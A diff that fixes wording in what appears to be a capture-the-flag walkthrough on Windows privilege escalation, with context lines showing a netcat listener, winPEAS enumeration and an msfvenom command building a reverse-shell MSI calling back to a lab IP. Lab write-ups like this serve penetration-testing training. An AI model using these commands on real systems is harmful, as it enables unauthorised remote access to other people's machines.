@@ -218,7 +218,7 @@ rlwrap nc -nlvp 4444
 
 ### **Enumeration with winPEASx64.exe** <a href="#enumeration-with-winpeasx64.exe" id="enumeration-with-winpeasx64.exe"></a>
 
-To perform an elevation of privileges on a Windows server, we will first use the `winPEAS` recognition tool.
+To perform privilege escalation on a Windows server, first run the `winPEAS` reconnaissance tool.
 
 {% embed url="https://github.com/peass-ng/PEASS-ng/releases/tag/20220214" %}
 
@@ -246,7 +246,7 @@ The `winPEAS` tool checks various system security settings. We are particularly 
 
 **Create a.msi file to get a shell reverse**
 
-To take advantage of this vulnerability, we will create a `.msi` file that, once executed, will provide us with a shell reverse. We use `msfvenom` to generate this file:
+To take advantage of this vulnerability, we will create a `.msi` file that, once executed, will provide us with a reverse shell. We use `msfvenom` to generate this file:
 
 ```bash
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 --platform windows -a x64 -f msi -o reverse.msi
